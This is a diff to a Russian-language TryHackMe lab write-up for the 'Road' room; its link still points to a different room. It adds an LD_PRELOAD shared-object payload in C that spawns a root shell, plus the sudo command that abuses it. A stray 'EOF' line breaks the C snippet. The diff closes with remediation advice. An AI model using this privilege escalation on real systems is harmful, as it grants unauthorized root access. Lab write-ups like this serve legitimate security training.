@@ -1,4 +1,4 @@
-# [TryHackMe](https://tryhackme.com): [Year of the Fox](https://tryhackme.com/room/yotf)
+# [TryHackMe](https://tryhackme.com): [Road](https://tryhackme.com/room/yotf)
 
 **Дата: 29.11.26**
 
@@ -243,18 +243,19 @@ sudo -l
 Нам нужно использовать простой код на `C`, который позволит нам запустить командную строку от `root`:
 
 ```C
-#include <stdio.h> 
-#include <sys/types.h> 
+#include <stdio.h>
+#include <sys/types.h>
 #include <stdlib.h>
-void _init() { 
-unsetenv("LD_PRELOAD"); 
-setgid(0); 
-setuid(0); 
-system("/bin/bash"); 
-}
-```
+#include <unistd.h>
 
-**Credit to [Candidate14](https://tryhackme.com/p/Candidate14)**
+void _init() {
+    unsetenv("LD_PRELOAD");
+    setgid(0);
+    setuid(0);
+    system("/bin/bash");
+}
+EOF
+```
 
 Теперь мы можем сохранить код с расширением `.c`, а назовём его.. например `get-root.c`. Давайте создадим файл:
 
@@ -291,6 +292,24 @@ gcc -fPIC -shared -o get-root.so get-root.c -nostartfiles
 А теперь меняем параметр `LD_PRELOAD`:
 
 ```bash
-sudo LD_PRELOAD=/home/webdeveloper/shell.so sky_backup_utility
+sudo LD_PRELOAD=/tmp/get-root.so sky_backup_utility
 ```
 
+![root whoami results](images/root-whoami-results.jpg)
+
+Наконец! Теперь у нас есть `root`! Читаем последний флаг:
+
+```bash
+cat /root/root.txt
+```
+
+И проходим машинку
+
+## РЕКОМЕНДАЦИИ ПО УСТРАНЕНИЮ УЯЗВИМОСТЕЙ:
+1. **Закрепить UserReset строго для одного пользователя, а так-же требовать старый пароль для того чтобы сделать новый**
+2. **Не оставлять почту admin@sky.thm в открытом месте. Можно было и написать "только администраторы могут делать это", а не оставлять почту**
+3. **Сделать защиту для загрузки файлов, чтобы люди не могли загружать файлы кроме расширений например как .png или .jpg, а так-же добавить в чёрный список файлы расширения .php, phtml и другие**
+4. **Очистить базу данных mango**
+5. **Забрать лишние sudo права у пользователя webdeveloper**
+
+Ну а я спатки ;o
